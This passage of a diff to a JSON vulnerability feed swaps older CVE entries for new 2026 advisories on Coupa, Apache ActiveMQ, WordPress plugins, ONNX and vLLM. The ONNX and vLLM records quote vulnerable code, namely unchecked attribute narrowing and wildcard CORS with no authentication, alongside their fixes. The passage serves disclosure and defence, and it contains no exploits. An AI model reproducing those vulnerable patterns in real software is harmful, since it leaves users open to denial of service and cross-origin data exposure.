-        "https://www.cve.org/CVERecord?id=CVE-1999-0625",
-        "https://www.cve.org/CVERecord?id=CVE-1999-0625"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0629",
-      "summary": "The ident/identd service is running.",
-      "cvssScore": 0,
-      "severity": "Low",
-      "published": "1999-01-01",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0629",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0629"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1732",
-      "summary": "Multiple cross-site scripting (XSS) vulnerabilities in Actinic Catalog 4.7.0 allow remote attackers to inject arbitrary web script or HTML via (1) the query string argument to certain .pl files, (2) the REFPAGE parameter to ca000007.pl, (3) PRODREF parameter to ss000007.pl, or (4) hop parameter to ca000001.pl.",
-      "cvssScore": 4.3,
+      "id": "CVE-2002-2299",
+      "summary": "PHP remote file inclusion vulnerability in thatfile.php in Thatware 0.3 through 0.5.2 allows remote attackers to execute arbitrary PHP code via the root_path parameter.",
+      "cvssScore": 6.8,
       "severity": "Medium",
       "published": "2002-12-31",
       "modified": null,
-      "cwe": null,
+      "cwe": "CWE-94",
       "references": [
-        "http://securitytracker.com/id?1003502",
-        "http://www.attrition.org/pipermail/vim/2006-July/000929.html",
-        "http://www.osvdb.org/27095",
-        "http://www.osvdb.org/27096",
-        "http://www.osvdb.org/27097"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0000.html",
+        "http://securitytracker.com/id?1005733",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10758",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0000.html",
+        "http://securitytracker.com/id?1005733"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-1338",
-      "summary": "Beck IPC GmbH IPC@CHIP TelnetD server generates different responses when given valid and invalid login names, which allows remote attackers to determine accounts on the system.",
-      "cvssScore": 5,
+      "id": "CVE-1999-1353",
+      "summary": "Nosque MsgCore 2.14 stores passwords in cleartext: (1) the administrator password in the AdmPasswd registry key, and (2) user passwords in the Userbase.dbf data file, which could allow local users to gain privileges.",
+      "cvssScore": 4.6,
       "severity": "Medium",
-      "published": "2001-05-24",
+      "published": "1999-09-07",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://cert.uni-stuttgart.de/archive/bugtraq/2001/06/msg00010.html",
-        "http://www.iss.net/security_center/static/6595.php",
-        "http://www.kb.cert.org/vuls/id/198979",
-        "http://www.securityfocus.com/archive/1/186418",
-        "http://www.securityfocus.com/bid/2773"
+        "http://marc.info/?l=ntbugtraq&m=93698162708211&w=2",
+        "http://marc.info/?l=ntbugtraq&m=93698162708211&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0767",
+      "summary": "Buffer overflow in Solaris libc, ufsrestore, and rcp via LC_MESSAGES environmental variable.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "1999-09-08",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://marc.info/?l=bugtraq&m=87602167420557&w=2",
+        "https://marc.info/?l=bugtraq&m=87602167420557&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-1183",
+      "summary": "The WebCache component in Oracle Files 9.0.3.1.0, 9.0.3.2.0, and 9.0.3.3.0 of Oracle Collaboration Suite Release 1 caches files despite the cacheability rules imposed by Oracle Files, which allows local users to gain access.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "2003-10-28",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://secunia.com/advisories/10088",
+        "http://www.oracle.com/technology/deploy/security/pdf/2003alert60.pdf",
+        "http://www.osvdb.org/2727",
+        "http://www.securityfocus.com/bid/8923",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/13545"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0714",
+      "summary": "Vulnerability in Compaq Tru64 UNIX edauth command.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "1999-02-15",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0714",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0714"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0374",
+      "summary": "Debian GNU/Linux cfengine package is susceptible to a symlink attack.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "1999-02-16",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0374",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0374"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-111037",
+      "summary": "A reflected Cross-Site Scripting (XSS) vulnerability in the Tenders module of the Coupa Supplier Portal SaaS platform. The vulnerability arises because the `list_item_function` parameter is reflected in the server’s response without proper output encoding or sanitisation, and is directly embedded within the context of a JavaScript event handler. An attacker with a low-privileged account could create a malicious URL containing JavaScript payloads which, when opened by a victim, would execute arbitrary scripts within the context of the victim’s browser. A successful exploit could allow the attacker to perform actions on the victim’s behalf, disclose accessible information or manipulate the user interface.",
+      "cvssScore": null,
+      "severity": "Medium",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111037",
+        "https://www.incibe.es/en/incibe-cert/notices/aviso/multiple-vulnerabilities-coupas-total-spend-management-platform"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-110935",
+      "summary": "The PFI plugin framework deployment routine does not validate path components when extracting archive entries to the local plugin repository. Archive entries containing relative path segments such as '..' are not rejected, allowing an unauthenticated local attacker to write files outside the plugin repository to arbitrary locations accessible with the current user's permissions which could result in full system compromise.",
+      "cvssScore": 6.7,
+      "severity": "Medium",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-110935",
+        "https://www.certvde.com/en/advisories/VDE-2026-121"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-111821",
+      "summary": "Improper input validation vulnerability in Apache ActiveMQ, Apache ActiveMQ KahaDB.\n\nA user can create a durable subscription with a clientId and subscription name that have a combined length > 65,535 (while separately being shorter) on a broker using KahaDB which can cause the broker to shutdown and be unrecoverable. \n\nThis issue affects Apache ActiveMQ: from 6.0.0 before 6.3.3, before 5.19.12; Apache ActiveMQ KahaDB: from 6.0.0 before 6.3.3, before 5.19.12.\n\nUsers are recommended to upgrade to version 6.4.0, 6.3.3 or 5.19.12, which fixes the issue.",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111821",
+        "https://lists.apache.org/thread/p8gxq66lmztkrls74wkz3xh9chqd0pwl",
+        "http://www.openwall.com/lists/oss-security/2026/11/03/19"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-120422",
+      "summary": "Sogou Input Method for Windows contains a vulnerability in the configuration retrieval mechanism of its SGTool.exe component. The application retrieves configuration data over unencrypted HTTP connections, allowing an attacker capable of manipulating network traffic to replace legitimate server responses with malicious configurations. An attacker can exploit this vulnerability to instruct SGTool.exe to download attacker-controlled files to arbitrary locations, including paths used by legitimate application components. This can result in arbitrary code execution when the downloaded files are subsequently executed or loaded by the application.",
+      "cvssScore": null,
+      "severity": "High",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-120422",
+        "https://pinyin.sogou.com/changelog.php",
+        "https://www.welivesecurity.com/en/eset-research/slippynunchucks-hijacks-sogou-input-methods-brand-promotion-mechanism-to-distribute-malware"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-115498",
+      "summary": "The Slim Jetpack plugin for WordPress is vulnerable to Stored Cross-Site Scripting via the 'g<PAGE_ID>-website (Website contact-field)' parameter in all versions up to, and including, 2.7.0.1 due to insufficient input sanitization and output escaping. This makes it possible for unauthenticated attackers to inject arbitrary web scripts in pages that will execute whenever a user accesses an injected page. The nonce and authentication checks on form submission are only enforced for logged-in users, allowing unauthenticated visitors to store payloads via any page containing the [contact-form] shortcode.",
+      "cvssScore": 5.7,
+      "severity": "Medium",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-115498",
+        "https://plugins.trac.wordpress.org/browser/slimjetpack/tags/2.7.0.1/modules/contact-form/admin.php#L232",
+        "https://plugins.trac.wordpress.org/browser/slimjetpack/tags/2.7.0.1/modules/contact-form/grunion-contact-form.php#L1277",
+        "https://plugins.trac.wordpress.org/browser/slimjetpack/tags/2.7.0.1/modules/contact-form/grunion-contact-form.php#L138",
+        "https://www.wordfence.com/threat-intel/vulnerabilities/id/9f66de2d-623d-4009-b05e-c764cecb5d91?source=cve"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-111038",
+      "summary": "CSV formula injection vulnerability in the export functionality of the Coupa Supplier Portal SaaS platform. The vulnerability arises because certain user-controlled data, such as event names or templates within the Tenders module, are not properly validated or sanitised before being included in CSV files generated by the application. An attacker with low privileges can input specially crafted values that begin with characters interpreted as formulas by spreadsheet applications. When a victim downloads and opens the generated file in a compatible client, the content may be interpreted as a formula, potentially leading to unauthorised actions such as the execution of commands via mechanisms such as DDE, access to information, or interaction with system resources under the victim’s context.",
+      "cvssScore": null,
+      "severity": "High",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111038",
+        "https://www.incibe.es/en/incibe-cert/notices/aviso/multiple-vulnerabilities-coupas-total-spend-management-platform"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-111036",
+      "summary": "Server-side request forgery (SSRF) vulnerability in the Coupa Supplier Portal SaaS platform, specifically in the document conversion functionality available in the ‘Contracts > Templates’ section. The vulnerability is due to insufficient validation of references to external resources processed by the Aspose.Words for Java library during DOCX-to-PDF conversion. An authenticated attacker with permissions to modify templates could upload a specially crafted DOCX document containing references to external resources, which would cause the server-side application to access URLs controlled by the attacker, resources on the internal network, or local files. A successful exploit could lead to the disclosure of sensitive information, such as configuration files, system files, credentials, environment variables and endpoints for internal services.",
+      "cvssScore": null,
+      "severity": "High",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111036",
+        "https://www.incibe.es/en/incibe-cert/notices/aviso/multiple-vulnerabilities-coupas-total-spend-management-platform"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-111822",
+      "summary": "Improper invalidation of cached authorizations vulnerability in Apache ActiveMQ, Apache ActiveMQ Runtime Config.\n\nAfter the runtime configuration plugin removes a principal's write grant on a destination, an authenticated connection opened before the change can keep sending to that destination, including through a new anonymous producer, while fresh connections and new explicit producers are denied.\n\nThis issue affects Apache ActiveMQ: from 6.0.0 before 6.3.3, before 5.19.12; Apache ActiveMQ Runtime Config: from 6.0.0 before 6.3.3, before 5.19.12.\n\nUsers are recommended to upgrade to version 6.4.0, 6.3.3 or 5.19.12, which fixes the issue.",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111822",
+        "https://lists.apache.org/thread/b5gop0kwsm4sr1pgdrfcd14q8hx942j5"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-108949",
+      "summary": "Denial of Service via OOM vulnerability in Apache ActiveMQ, ActiveMQ Broker.\n\nAn authenticated OpenWire client that sends a ConsumerInfo for a temporary queue/topic owned by another connection is rejected with InvalidDestinationException, but the rejected Subscription is left behind in the region's subscriptions map. Repeating the request leaks broker heap until OOM because the broker does not clean up the rejected subscriptions in the map.\n\nThis issue affects Apache ActiveMQ: from 6.0.0 before 6.3.3, before 5.19.12; ActiveMQ Broker: from 6.0.0 before 6.3.3, before 5.19.12.\n\nUsers are recommended to upgrade to version 6.4.0, 6.3.3, or 5.19.12, which fixes the issue.",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-108949",
+        "https://lists.apache.org/thread/2l1jbc8j88w1n9bd44vm9bjtj9t3o80n",
+        "http://www.openwall.com/lists/oss-security/2026/11/03/18"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-110022",
+      "summary": "The PFI plugin framework deploys executable assemblies (DLLs) from a signed plugin package into the local plugin repository and loads them via reflection, but the deployment routine processes archive entries that were never covered by the signature verification. An unauthenticated local attacker can replace an unsigned DLL outside the signed prefix in the archive passes verification and overwrites the legitimate signed assembly at the same destination path. The plugin loader then instantiates the attacker-supplied code without any additional integrity check resulting in a full compromise of the affected systems.",
+      "cvssScore": 6.7,
+      "severity": "Medium",
+      "published": "2026-11-04",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-110022",
+        "https://www.certvde.com/en/advisories/VDE-2026-121"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-12859",
+      "summary": "Missing Authorization vulnerability in Caz Informatics Services Trade Inc. Advancity ALMS Cloud allows Accessing Functionality Not Properly Constrained by ACLs.\n\nThis issue affects Advancity ALMS Cloud: through 2026-10-08. NOTE: The vendor was contacted early about this disclosure but did not respond in any way.",
+      "cvssScore": 4.2,
+      "severity": "Medium",
+      "published": "2026-10-08",
+      "modified": "2026-11-04",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-12859",
+        "https://siberguvenlik.gov.tr/guvenlik-bildirimleri/detay/tr-26-1276"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0334",
+      "summary": "BitchX IRC client 1.0c20cvs and earlier allows attackers to cause a denial of service (core dump) via certain channel mode changes that are not properly handled in names.c.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "2003-05-10",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000655",
+        "http://marc.info/?l=bugtraq&m=105259643606984&w=2",
+        "http://www.mandriva.com/security/advisories?name=MDKSA-2003:069",
+        "http://www.securityfocus.com/bid/7551",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/12008"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-14311",
+      "summary": "The Booking for Appointments and Events Calendar – Amelia plugin for WordPress is vulnerable to unauthorized access and modification of data due to a missing ownership verification on /users/customers/<id> endpoint  in all versions up to, and including, 2.4.4. This makes it possible for authenticated attackers, with wpamelia-provider role, to view and modify arbitrary customers, including password reset. Takeover of WordPress user accounts, with the roles up to Editor, is also possible if that user had made an Amelia booking. This vulnerability affects only the Premium version of the plugin, where the Employee Panel is present.",
+      "cvssScore": 4.2,
+      "severity": "Medium",
+      "published": "2026-09-18",
+      "modified": "2026-09-18",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-14311",
+        "https://plugins.trac.wordpress.org/changeset/3614392",
+        "https://www.wordfence.com/threat-intel/vulnerabilities/id/df09d88a-2cda-4ab1-99a0-c54e98cf59e5?source=cve"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-11432",
+      "summary": "Rejected reason: This CVE ID has been rejected or withdrawn by its CVE Numbering Authority.",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-09-18",
+      "modified": "2026-09-18",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-11432"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-15565",
+      "summary": "A flaw was found in Undertow. A remote attacker can cause Out of Memory on websockets endpoint without authentication on any @ServerEndpoint class that has any @OnMessage method. This allows an attacker to cause Denial of Service attack without authentication and using only a standard WebSocket handshake.",
+      "cvssScore": 8.1,
+      "severity": "High",
+      "published": "2026-08-11",
+      "modified": "2026-09-18",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-15565",
+        "https://access.redhat.com/errata/RHSA-2026:53644",
+        "https://access.redhat.com/errata/RHSA-2026:53645",
+        "https://access.redhat.com/errata/RHSA-2026:53646",
+        "https://access.redhat.com/errata/RHSA-2026:53806"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-16582",
+      "summary": "The Booking for Appointments and Events Calendar – Amelia plugin for WordPress is vulnerable to unauthorized modification of data in all versions up to, and including, 2.4.5. This is due to the plugin accepting a client-supplied package-redemption identifier as proof of payment without validating it. This makes it possible for unauthenticated attackers to create approved appointment bookings without completing payment",
+      "cvssScore": 5.3,
+      "severity": "Medium",
+      "published": "2026-09-18",
+      "modified": "2026-09-18",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-16582",
+        "https://plugins.trac.wordpress.org/changeset/3640186",
+        "https://www.wordfence.com/threat-intel/vulnerabilities/id/9e0c6f83-f4ca-4891-b2db-e2ac49d96ee5?source=cve"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0632",
+      "summary": "Adobe Reader 6.0 does not properly handle null characters when splitting a filename path into components, which allows remote attackers to execute arbitrary code via a file with a long extension that is not normally handled by Reader, triggering a buffer overflow.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2004-07-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.adobe.com/support/techdocs/330527.html",
+        "http://www.adobe.com/support/techdocs/34222.htm",
+        "http://www.idefense.com/application/poi/display?id=116&type=vulnerabilities",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16667",
+        "http://www.adobe.com/support/techdocs/330527.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-1331",
+      "summary": "netcfg 2.16-1 in Red Hat Linux 4.2 allows the Ethernet interface to be controlled by users on reboot when an option is set, which allows local users to cause a denial of service by shutting down the interface.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "1999-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.iss.net/security_center/static/7245.php",
+        "http://www.redhat.com/support/errata/rh42-errata-general.html#netcfg",
+        "http://www.iss.net/security_center/static/7245.php",
+        "http://www.redhat.com/support/errata/rh42-errata-general.html#netcfg"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1506",
+      "summary": "Multiple cross-site scripting (XSS) vulnerabilities in WebCalendar allow remote attackers to inject arbitrary web script via (1) view_entry.php, (2) view_d.php, (3) usersel.php, (4) datesel.php, (5) trailer.php, or (6) styles.php, as demonstrated using img srg tags.",
+      "cvssScore": 4.3,
+      "severity": "Medium",
+      "published": "2004-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=110011618724455&w=2",
+        "http://secunia.com/advisories/13164",
+        "http://www.securityfocus.com/bid/11651",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/18026",
+        "http://marc.info/?l=bugtraq&m=110011618724455&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1865",
+      "summary": "Cross-site scripting (XSS) vulnerability in the administration panel in bBlog 0.7.2 allows remote authenticated users with superuser privileges to inject arbitrary web script or HTML via a blog name ($blogname).  NOTE: if administrators are normally allowed to add HTML by other means, e.g. through Smarty templates, then this issue would not give any additional privileges, and thus would not be considered a vulnerability.",
+      "cvssScore": 4.8,
+      "severity": "Medium",
+      "published": "2004-03-26",
+      "modified": null,
+      "cwe": "CWE-79",
+      "references": [
+        "http://marc.info/?l=bugtraq&m=108034226717745&w=2",
+        "http://securitytracker.com/id?1009564",
+        "http://www.osvdb.org/10510",
+        "http://www.securityfocus.com/bid/13397",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15635"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-115921",
+      "summary": "## Summary\n\nONNX shape inference did not safely validate the required Scan `num_scan_inputs` attribute. Two malformed values could terminate or disrupt the process:\n\n1. If the attribute was missing, `ctx.getAttribute(\"num_scan_inputs\")` returned null and was dereferenced.\n2. If the attribute was negative, conversion to `size_t` produced a very large value that reached a vector allocation and raised `std::length_error`.\n\nThe negative-value variant passed `onnx.checker.check_model()` before reaching shape inference.\n\n## Technical details\n\nThe vulnerable Scan inference implementations used the following pattern:\n\n```cpp\nauto num_scan_inputs =\n    narrow_cast<size_t>(ctx.getAttribute(\"num_scan_inputs\")->i());\n```\n\nThis code neither checked the returned pointer nor rejected a negative signed value before converting it to an unsigned size. The pattern was present in the current Scan inference function and the older opset 8 and 9 paths.\n\nThe fix uses the required-attribute helper and checked narrowing:\n\n```cpp\nauto num_scan_inputs =\n    narrow<size_t>(getRequiredAttributeInt(ctx, \"num_scan_inputs\"));\n```\n\n## Impact\n\nAn application that performs shape inference on an untrusted model can be terminated or forced into an exceptional allocation path, causing denial of service. No confidentiality or integrity impact was demonstrated.\n\n## Affected versions\n\n- Affected: ONNX 1.4.0 through 1.21.0\n- Patched: ONNX 1.22.0\n\nONNX 1.4.0 is the first release containing the vulnerable Scan shape-inference implementation.\n\n## Remediation\n\nUpgrade to ONNX 1.22.0 or later.\n\n- Fix: [onnx/onnx#7916](https://github.com/onnx/onnx/pull/7916)\n- Commit: [`dd6bc92ea`](https://github.com/onnx/onnx/commit/dd6bc92ea39fd2274fd671f0734b0b8b558356f5)\n\nBoth reported models were re-tested against the published ONNX 1.23.2 wheel and correctly raise `InferenceError`.\n\n## Severity\n\nThe vulnerable ONNX component processes the malicious model through a local library API or file boundary and is not itself bound to a network stack. Applications that expose ONNX model processing over a network should calculate an Environmental score with Modified Attack Vector set to Network.\n\nThe two triggers remain in one advisory because they affect the same required attribute, share the same unsafe conversion path and remediation, and were fixed in the same release.",
+      "cvssScore": 6.2,
+      "severity": "Medium",
+      "published": "2026-10-28",
+      "modified": "2026-10-28",
+      "cwe": {
+        "cwe_id": "CWE-195",
+        "name": "Signed to Unsigned Conversion Error"
+      },
+      "references": [
+        "https://github.com/onnx/onnx/security/advisories/GHSA-m4pr-6v3c-6fgr",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-115921",
+        "https://github.com/onnx/onnx/pull/7916",
+        "https://github.com/onnx/onnx/commit/dd6bc92ea39fd2274fd671f0734b0b8b558356f5",
+        "https://github.com/onnx/onnx/releases/tag/v1.22.0"
+      ],
+      "vulnerableProducts": [
+        "onnx pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-115919",
+      "summary": "## Summary\n\nONNX shape inference performed an out-of-bounds read when processing a malformed RNN, GRU, or LSTM node from opsets 1–6 whose first input had a rank other than three.\n\n`RNNShapeInference_opset1_to_6()` checked whether the input shape was present but accessed `dim(0)` and `dim(1)` without first checking its rank. A crafted model could therefore terminate a process that called `onnx.shape_inference.infer_shapes()`. The model passed `onnx.checker.check_model()` before reaching the vulnerable path.\n\n## Technical details\n\nThe vulnerable code read dimensions unconditionally:\n\n```cpp\nif (hasInputShape(ctx, 0)) {\n  const auto& first_input_shape = getInputShape(ctx, 0);\n  seq_length = first_input_shape.dim(0);\n  batch_size = first_input_shape.dim(1);\n}\n```\n\nFor an undersized shape, protobuf's repeated-field access read outside the intended array in release builds. The observed result was SIGSEGV; sanitizer and debug builds terminated on a protobuf bounds check.\n\nThe newer opset 7–13 and opset 14+ inference paths already required the first input to have rank three and were not affected.\n\n## Impact\n\nAn application that performs shape inference on an untrusted model can be terminated, causing denial of service. Exploitation does not require privileges or human interaction once the model is processed. No confidentiality or integrity impact was demonstrated.\n\n## Affected versions\n\n- Affected: ONNX through 1.21.0\n- Patched: ONNX 1.22.0\n\nThe vulnerable schemas are limited to RNN and LSTM opsets 1–6 and GRU opsets 3–6.\n\n## Remediation\n\nUpgrade to ONNX 1.22.0 or later. The fix validates that the first input has rank three before accessing its dimensions.\n\n- Fix: [onnx/onnx#7879](https://github.com/onnx/onnx/pull/7879)\n- Commit: [`92e541266`](https://github.com/onnx/onnx/commit/92e541266af5dd38cfa48aeb92206f4268a066cd)\n\nThe original malformed model was also re-tested against the published ONNX 1.23.2 wheel and correctly raises `InferenceError`.\n\n## Severity\n\nThe vulnerable ONNX component processes the malicious model through a local library API or file boundary and is not itself bound to a network stack. Applications that expose ONNX model processing over a network should calculate an Environmental score with Modified Attack Vector set to Network.",
+      "cvssScore": 6.2,
+      "severity": "Medium",
+      "published": "2026-10-28",
+      "modified": "2026-10-28",
+      "cwe": {
+        "cwe_id": "CWE-125",
+        "name": "Out-of-bounds Read"
+      },
+      "references": [
+        "https://github.com/onnx/onnx/security/advisories/GHSA-48m4-24cq-37qf",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-115919",
+        "https://github.com/onnx/onnx/pull/7879",
+        "https://github.com/onnx/onnx/commit/92e541266af5dd38cfa48aeb92206f4268a066cd",
+        "https://github.com/onnx/onnx/releases/tag/v1.22.0"
+      ],
+      "vulnerableProducts": [
+        "onnx pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-115917",
+      "summary": "### Summary\n\nThe OpenAI-compatible server registers Starlette `CORSMiddleware` with\n`allowed_origins` defaulting to `[\"*\"]`, and performs no authentication unless\n`--api-key` (or `VLLM_API_KEY`) is configured. A web page on any origin can send\nrequests to a vLLM server that the victim's browser can reach (for example\n`localhost` or an internal/VPN address) and read the responses. The default\n`allow_credentials=False` blocks cookie-bearing cross-origin requests; because\nvLLM authenticates with a bearer header rather than cookies, the wildcard still\npermits untokenized access to an unauthenticated server and read access when the\ncaller already holds a token.\n\n### Details\n\nAffected components\n\n- `vllm/entrypoints/launchers/cli_args.py` - `allowed_origins` default value.\n- `vllm/entrypoints/serve/middleware/register.py` - `CORSMiddleware`\n  registration.\n- `vllm/entrypoints/serve/middleware/authenticate.py` - auth middleware and its\n  guarded path prefixes.\n\n Root cause\n\n`vllm/entrypoints/launchers/cli_args.py`:\n\n```python\nallow_credentials: bool = False\n\"\"\"Allow credentials.\"\"\"\nallowed_origins: list[str] = field(default_factory=lambda: [\"*\"])\n\"\"\"Allowed origins.\"\"\"\n```\n\n`vllm/entrypoints/serve/middleware/register.py`:\n\n```python\napp.add_middleware(\n    CORSMiddleware,\n    allow_origins=args.allowed_origins,\n    allow_credentials=args.allow_credentials,\n    allow_methods=args.allowed_methods,\n    allow_headers=args.allowed_headers,\n)\n```\n\nThe auth middleware is added only when a token is configured and guards only the\n`/v1`, `/v2`, `/inference`, and `/cohere` prefixes. `/v1/load_lora_adapter` and\n`/v1/unload_lora_adapter` are inside `/v1` and therefore do require a key when\none is set; they are open only when no key is configured and dynamic LoRA\nupdating is enabled.\n\n### Impact\n\n- A malicious page can enumerate models (`GET /v1/models`), issue\n  `POST /v1/chat/completions`, consume GPU time, and read model output through\n  the victim's browser.\n- When the server is reachable only from the victim's network, the browser acts\n  as a proxy a remote website could not otherwise use.\n- With `allow_credentials=False`, cookie-based CSRF does not apply; the exposure\n  is cross-origin request execution and response disclosure.\n\nThis advisory was fixed in [MR61009](https://github.com/vllm-project/vllm/pull/61009).",
+      "cvssScore": 3.4,
+      "severity": "Low",
+      "published": "2026-10-28",
+      "modified": "2026-10-28",
+      "cwe": {
+        "cwe_id": "CWE-942",
+        "name": "Permissive Cross-domain Security Policy with Untrusted Domains"
+      },
+      "references": [
+        "https://github.com/vllm-project/vllm/security/advisories/GHSA-vvpg-rrww-wpmh",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-115917",
+        "https://github.com/vllm-project/vllm/pull/61009",
+        "https://github.com/vllm-project/vllm/commit/fcae5c98870ff2c20659731dce7ba3a3ff0d48aa",
+        "https://github.com/vllm-project/vllm/releases/tag/v0.32.0"
+      ],
+      "vulnerableProducts": [
+        "vllm pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0236",
+      "summary": "Integer signedness errors in the POP3 client for Mirabilis ICQ Pro 2003a allow remote attackers to execute arbitrary code via the (1) Subject or (2) Date headers.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2003-05-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/vulnwatch/2003-q2/0051.html",
